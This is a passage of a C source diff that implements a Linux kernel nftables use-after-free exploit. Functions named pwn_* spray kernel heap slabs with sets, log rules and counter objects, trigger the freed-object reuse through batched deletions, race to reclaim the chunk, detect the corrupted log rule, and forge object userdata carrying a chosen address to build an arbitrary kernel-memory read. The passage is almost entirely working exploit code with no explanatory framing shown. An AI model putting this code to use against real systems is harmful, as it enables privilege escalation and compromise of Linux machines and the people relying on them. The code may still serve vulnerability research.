+    nftnl_chain_free(chain);
+}
+
+
+static void pwn_create_dynset_rule(struct mnl_nlmsg_batch *batch, uint32_t seq,
+    char *chain_name, char *dynset_set_name)
+{
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    nftnl_rule_set_u32(rule, NFTNL_RULE_FAMILY, pwn_family);
+    nftnl_rule_set_str(rule, NFTNL_RULE_TABLE, pwn_table);
+    nftnl_rule_set_str(rule, NFTNL_RULE_CHAIN, chain_name);
+
+    struct nftnl_expr *payload = nftnl_expr_alloc("payload");
+    if (payload == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u32(payload, NFTNL_EXPR_PAYLOAD_BASE, NFT_PAYLOAD_INNER_HEADER);
+    nftnl_expr_set_u32(payload, NFTNL_EXPR_PAYLOAD_OFFSET, 0);
+    nftnl_expr_set_u32(payload, NFTNL_EXPR_PAYLOAD_LEN, 1);
+    nftnl_expr_set_u32(payload, NFTNL_EXPR_PAYLOAD_DREG, NFT_REG_1);
+
+    nftnl_rule_add_expr(rule, payload);
+
+    struct nftnl_expr *dynset = nftnl_expr_alloc("dynset");
+    if (dynset == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_str(dynset, NFTNL_EXPR_DYNSET_SET_NAME, dynset_set_name);
+    nftnl_expr_set_u32(dynset, NFTNL_EXPR_DYNSET_OP, htonl(NFT_DYNSET_OP_UPDATE));
+    nftnl_expr_set_u32(dynset, NFTNL_EXPR_DYNSET_FLAGS, NFT_DYNSET_F_EXPR);
+    nftnl_expr_set_u32(dynset, NFTNL_EXPR_DYNSET_SREG_KEY, NFT_REG_1);
+
+    struct nftnl_expr *counter = nftnl_expr_alloc("counter");
+    if (counter == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_add_expr(dynset, NFTNL_EXPR_DYNSET_EXPR, counter);
+
+    struct nftnl_expr *quota = nftnl_expr_alloc("quota");
+    if (quota == NULL) {
+        errx(1, "Cannot into nftnl_expr_alloc()");
+    }
+
+    nftnl_expr_set_u64(quota, NFTNL_EXPR_QUOTA_BYTES, 0x7fffffffffffffff);
+
+    nftnl_expr_add_expr(dynset, NFTNL_EXPR_DYNSET_EXPR, quota);
+
+    nftnl_rule_add_expr(rule, dynset);
+
+    struct nlmsghdr *nlh = nftnl_rule_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWRULE,
+        pwn_family,
+        NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK,
+        seq
+    );
+    nftnl_rule_nlmsg_build_payload(nlh, rule);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_rule_free(rule);
+}
+
+
+static void pwn_prepare(struct mnl_socket *nl)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_prepare\n");
+
+    seq = time(NULL);
+
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    pwn_create_table(batch, seq++);
+
+    pwn_create_chain(batch, seq++, pwn_lookup_chain);
+
+    pwn_create_chain(batch, seq++, pwn_log_chain);
+    /* load "nft_log.ko" now to reduce noise when racing */
+    pwn_create_log_rule(batch, seq++, pwn_log_chain, log_prefix);
+
+    pwn_create_dynset_set(batch, seq++, pwn_dynset_set, 0);
+    pwn_create_dynset_chain(batch, seq++, pwn_dynset_chain);
+    pwn_create_dynset_rule(batch, seq++, pwn_dynset_chain, pwn_dynset_set);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_spray(struct mnl_socket *nl)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_spray\n");
+
+    memset(uaf_set_key, 0, sizeof(uaf_set_key));
+    uaf_set_key[4] = 0x90;
+
+    char set_userdata_buf[0x100] = {};
+
+    char *set_userdata;
+    uint32_t set_userdata_size;
+    if (cfg_race_set_slab == 0) {
+        set_userdata = NULL;
+        set_userdata_size = 0;
+    }
+    else {
+        set_userdata = set_userdata_buf;
+        set_userdata_size = sizeof(set_userdata_buf);
+    }
+
+    seq = time(NULL);
+
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = - 0x50; spray < 10; ++ spray) {
+        if (spray == 0) {
+            pwn_create_set(batch, seq++, pwn_lookup_set, spray, NFT_SET_ANONYMOUS, sizeof(uaf_set_key), 0, set_userdata, set_userdata_size);
+        }
+        else {
+            char *set_name;
+            asprintf(&set_name, "spray_set_%04hx", spray);
+            pwn_create_set(batch, seq++, set_name, spray, NFT_SET_ANONYMOUS, sizeof(uaf_set_key), 0, set_userdata, set_userdata_size);
+        }
+    }
+
+    for (int spray = - 0x60; spray < 0x21; ++ spray) {
+        if (spray == 0) {
+            pwn_create_lookup_set_elem(batch, seq++, pwn_lookup_set, uaf_set_key, sizeof(uaf_set_key));
+        }
+        else {
+            pwn_create_log_rule(batch, seq++, pwn_log_chain, log_prefix);
+        }
+    }
+
+    for (int spray = 1; spray < 10; ++ spray) {
+        char *obj_name;
+        asprintf(&obj_name, "spray_obj_%04hx", spray);
+        char obj_userdata[uaf_chunk_size];
+        memset(obj_userdata, 'B', sizeof(obj_userdata));
+        append_new_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name, obj_userdata, sizeof(obj_userdata));
+    }
+
+    pwn_create_lookup_rule(batch, seq++, pwn_lookup_chain, pwn_lookup_set);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_delay_spray_set(struct mnl_socket *nl)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_delay_spray_set\n");
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    pwn_create_set(batch, seq++, "set_delay", 1, 0, sizeof(uint64_t), 0, NULL, 0);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_delay_spray_set_elem(struct mnl_socket *nl, uint64_t *set_elem_key, uint64_t set_elem_key_end)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, pwn_family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, pwn_table);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, "set_delay");
+
+    uint64_t count = set_elem_key_end - (*set_elem_key);
+    if (count > 0x800) {
+        count = 0x800;
+    }
+    while (count > 0) {
+        -- count;
+
+        struct nftnl_set_elem *set_elem = nftnl_set_elem_alloc();
+        if (set_elem == NULL) {
+            errx(1, "Cannot into nftnl_set_elem_alloc()");
+        }
+
+        nftnl_set_elem_set(set_elem, NFTNL_SET_ELEM_KEY, set_elem_key, sizeof(*set_elem_key));
+
+        nftnl_set_elem_add(set, set_elem);
+
+        ++ (*set_elem_key);
+    }
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_NEWSETELEM,
+        NFPROTO_INET,
+        NLM_F_CREATE | NLM_F_EXCL | NLM_F_ACK,
+        seq++
+    );
+    nftnl_set_elems_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_trigger(struct mnl_socket *nl)
+{
+    struct mnl_nlmsg_batch *batch;
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_trigger\n");
+
+    seq = time(NULL);
+    batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    append_del_rule(batch, seq++, NFPROTO_INET, "testfirewall", pwn_lookup_chain, -1);
+
+    for (int spray = 2; spray < 10; spray += 2) {
+        char *set_name;
+        asprintf(&set_name, "spray_set_%04hx", spray);
+        append_del_set(batch, seq++, NFPROTO_INET, "testfirewall", set_name);
+    }
+
+    append_del_set(batch, seq++, NFPROTO_INET, "testfirewall", "set_delay");
+
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, pwn_family);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, pwn_table);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, pwn_lookup_set);
+
+    struct nftnl_set_elem *set_elem = nftnl_set_elem_alloc();
+    if (set_elem == NULL) {
+        errx(1, "Cannot into nftnl_set_elem_alloc()");
+    }
+
+    nftnl_set_elem_set(set_elem, NFTNL_SET_ELEM_KEY, uaf_set_key, sizeof(uaf_set_key));
+
+    nftnl_set_elem_add(set, set_elem);
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        NFT_MSG_DELSETELEM,
+        NFPROTO_INET,
+        NLM_F_CREATE | NLM_F_EXCL | NLM_F_ACK,
+        seq++
+    );
+    nftnl_set_elems_nlmsg_build_payload(nlh, set);
+    mnl_nlmsg_batch_next(batch);
+
+    nftnl_set_free(set);
+
+    for (int spray = 2; spray < 10; spray += 2) {
+        char *obj_name;
+        asprintf(&obj_name, "spray_obj_%04hx", spray);
+        append_del_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name);
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_race(struct mnl_socket *nl)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_race\n");
+
+    uint32_t set_desc_size;
+    if (cfg_race_set_slab == 0) {
+        set_desc_size = 0x0c;
+    }
+    else {
+        set_desc_size = 0x10;
+    }
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = 0; spray != 0x20; ++ spray) {
+        char *set_name;
+        asprintf(&set_name, "race_set_%04hx", spray);
+        pwn_create_set(batch, seq++, set_name, spray, NFT_SET_ANONYMOUS, sizeof(uaf_set_key), set_desc_size, NULL, 0);
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_new_obj(struct mnl_socket *nl)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_new_obj\n");
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = 0; spray < 0x40; ++ spray) {
+        char *obj_name;
+        asprintf(&obj_name, "uaf_obj_%04hx_", spray);
+
+        char obj_userdata[uaf_chunk_size];
+        memset(obj_userdata, 'C', sizeof(obj_userdata));
+        memcpy(obj_userdata, obj_name, strlen(obj_name));
+
+        append_new_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name, obj_userdata, sizeof(obj_userdata));
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+int uaf_obj_serial = -1;
+uint64_t uaf_log_handle = -1;
+
+
+static int pwn_uaf_dump_rule_cb(const struct nlmsghdr *nlh, void *data)
+{
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    if (nftnl_rule_nlmsg_parse(nlh, rule) < 0) {
+        errx(1, "Cannot into nftnl_rule_nlmsg_parse()");
+    }
+
+    struct nftnl_expr_iter *expr_iter = nftnl_expr_iter_create(rule);
+    while (1) {
+        struct nftnl_expr *expr = nftnl_expr_iter_next(expr_iter);
+        if (expr == NULL)
+            break;
+        const char *name = nftnl_expr_get_str(expr, NFTNL_EXPR_NAME);
+        if (strcmp(name, "log") == 0) {
+            const char *prefix = nftnl_expr_get_str(expr, NFTNL_EXPR_LOG_PREFIX);
+            if (strcmp(prefix, log_prefix) != 0) {
+                int serial = -1;
+                int res = sscanf(prefix, "uaf_obj_%x_", &serial);
+                if (res == 1) {
+                    uaf_obj_serial = serial;
+                }
+
+                uaf_log_handle = nftnl_rule_get_u64(rule, NFTNL_RULE_HANDLE);
+
+                printf("\nDetected UAF with uaf_obj_serial=%x reusing uaf_log_handle=%lx:", uaf_obj_serial, uaf_log_handle);
+                hex_dump(prefix, strlen(prefix));
+            }
+        }
+    }
+    nftnl_expr_iter_destroy(expr_iter);
+
+    nftnl_rule_free(rule);
+
+    return MNL_CB_OK;
+}
+
+
+static void pwn_uaf_dump_rule(struct mnl_socket *nl)
+{
+    uint32_t portid, seq;
+    int ret;
+
+    printf("pwn_uaf_dump_rule\n");
+
+    seq = time(NULL);
+
+    struct nftnl_rule *rule = nftnl_rule_alloc();
+    if (rule == NULL) {
+        errx(1, "Cannot into nftnl_rule_alloc()");
+    }
+
+    nftnl_rule_set_str(rule, NFTNL_RULE_TABLE, "testfirewall");
+
+    struct nlmsghdr *nlh = nftnl_rule_nlmsg_build_hdr(
+        mnl_batch_buffer,
+        NFT_MSG_GETRULE,
+        NFPROTO_INET,
+        NLM_F_DUMP | NLM_F_ACK,
+        seq
+    );
+    nftnl_rule_nlmsg_build_payload(nlh, rule);
+    nftnl_rule_free(rule);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, nlh, nlh->nlmsg_len) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    while (ret > 0) {
+        ret = mnl_cb_run(mnl_batch_buffer, ret, seq, portid, pwn_uaf_dump_rule_cb, NULL);
+        if (ret <= 0)
+            break;
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_del_rule(struct mnl_socket *nl)
+{
+    struct mnl_nlmsg_batch *batch;
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_del_rule\n");
+
+    seq = time(NULL);
+    batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    append_del_rule(batch, seq++, NFPROTO_INET, "testfirewall", pwn_log_chain, uaf_log_handle);
+
+    for (int spray = 2; spray < 15; spray += 3) {
+        char *obj_name;
+        asprintf(&obj_name, "uaf_obj_%04hx_", (uaf_obj_serial + spray) % 0x40);
+        append_del_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name);
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+char uaf_obj_userdata[uaf_chunk_size];
+int uaf_obj_userdata_valid = 0;
+
+
+static int pwn_uaf_dump_obj_cb(const struct nlmsghdr *nlh, void *data)
+{
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    if (obj == NULL) {
+        errx(1, "Cannot into nftnl_obj_alloc()");
+    }
+
+    if (nftnl_obj_nlmsg_parse(nlh, obj) < 0) {
+        errx(1, "Cannot into nftnl_obj_nlmsg_parse()");
+    }
+
+    uint32_t userdata_len;
+    const void *userdata = nftnl_obj_get_data(obj, NFTNL_OBJ_USERDATA, &userdata_len);
+
+    hex_dump(userdata, userdata_len);
+    if (userdata_len == sizeof(uaf_obj_userdata)) {
+        memcpy(uaf_obj_userdata, userdata, sizeof(uaf_obj_userdata));
+        uaf_obj_userdata_valid = 1;
+    }
+
+    nftnl_obj_free(obj);
+
+    return MNL_CB_OK;
+}
+
+
+static void pwn_uaf_dump_obj(struct mnl_socket *nl)
+{
+    uint32_t portid, seq;
+    int ret;
+
+    char *obj_name;
+    asprintf(&obj_name, "uaf_obj_%04hx_", uaf_obj_serial);
+
+    printf("pwn_uaf_dump_obj %s\n", obj_name);
+
+    seq = time(NULL);
+
+    struct nftnl_obj *obj = nftnl_obj_alloc();
+    if (obj == NULL) {
+        errx(1, "Cannot into nftnl_obj_alloc()");
+    }
+
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_FAMILY, NFPROTO_INET);
+    nftnl_obj_set_str(obj, NFTNL_OBJ_TABLE, "testfirewall");
+    nftnl_obj_set_str(obj, NFTNL_OBJ_NAME, obj_name);
+    nftnl_obj_set_u32(obj, NFTNL_OBJ_TYPE, NFT_OBJECT_COUNTER);
+
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_batch_buffer,
+        NFT_MSG_GETOBJ,
+        NFPROTO_INET,
+        NLM_F_ACK,
+        seq
+    );
+    nftnl_obj_nlmsg_build_payload(nlh, obj);
+    nftnl_obj_free(obj);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, nlh, nlh->nlmsg_len) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    while (ret > 0) {
+        ret = mnl_cb_run(mnl_batch_buffer, ret, seq, portid, pwn_uaf_dump_obj_cb, NULL);
+        if (ret <= 0)
+            break;
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_uaf_del_obj(struct mnl_socket *nl, char *obj_name_fmt, int serial)
+{
+    struct mnl_nlmsg_batch *batch;
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_uaf_del_obj %s %x\n", obj_name_fmt, serial);
+
+    seq = time(NULL);
+    batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = 0; spray < 15; spray += 3) {
+        char *obj_name;
+        asprintf(&obj_name, obj_name_fmt, (serial + spray) % 0x40);
+        append_del_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name);
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_read_new_obj(struct mnl_socket *nl, uint64_t addr)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_read_new_obj %lx\n", addr);
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = 0; spray < 0x40; ++ spray) {
+        char *obj_name;
+        asprintf(&obj_name, "read_obj_%04hx_", spray);
+
+        char obj_userdata[uaf_chunk_size];
+        memcpy(obj_userdata, uaf_obj_userdata, sizeof(obj_userdata));
+        memcpy(obj_userdata + 0x14, obj_name, strlen(obj_name));
+        * (uint64_t *) (obj_userdata + 0x68) = 0xffffffffffffffff;
+        * (uint64_t *) (obj_userdata + 0x78) = addr;
+
+        append_new_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name, obj_userdata, sizeof(obj_userdata));
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+int read_obj_serial = -1;
+uint64_t read_quota_consumed = 0;
+
+
+static int pwn_read_dump_set_elem_cb_elem(struct nftnl_expr *expr, void *data)
+{
+    struct nftnl_set_elem *set_elem = data;
+
+    const char *name = nftnl_expr_get_str(expr, NFTNL_EXPR_NAME);
+    if (strcmp(name, "quota") == 0) {
+        uint64_t bytes = nftnl_expr_get_u64(expr, NFTNL_EXPR_QUOTA_BYTES);
+        if (bytes == 0xffffffffffffffff) {
+            uint32_t set_elem_key_len = -1;
+            const void *set_elem_key = nftnl_set_elem_get(set_elem, NFTNL_SET_ELEM_KEY, &set_elem_key_len);
+
+            printf("\nread expr:");
+            hex_dump(set_elem_key, set_elem_key_len);
+
+            nftnl_expr_fprintf(stdout, expr, NFTNL_OUTPUT_DEFAULT, 0);
+            printf("\n");
+
+            int serial = -1;
+            int res = sscanf(set_elem_key, "read_obj_%x_", &serial);
+            if (res == 1) {
+                read_obj_serial = serial;
+                read_quota_consumed = nftnl_expr_get_u64(expr, NFTNL_EXPR_QUOTA_CONSUMED);
+            }
+        }
+    }
+
+    return MNL_CB_OK;
+}
+
+
+static int pwn_read_dump_set_elem_cb(const struct nlmsghdr *nlh, void *data)
+{
+    struct nftnl_set *set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    if (nftnl_set_elems_nlmsg_parse(nlh, set) < 0) {
+        errx(1, "Cannot into nftnl_set_elems_nlmsg_parse()");
+    }
+
+    struct nftnl_set_elems_iter *set_elems_iter = nftnl_set_elems_iter_create(set);
+    while (1) {
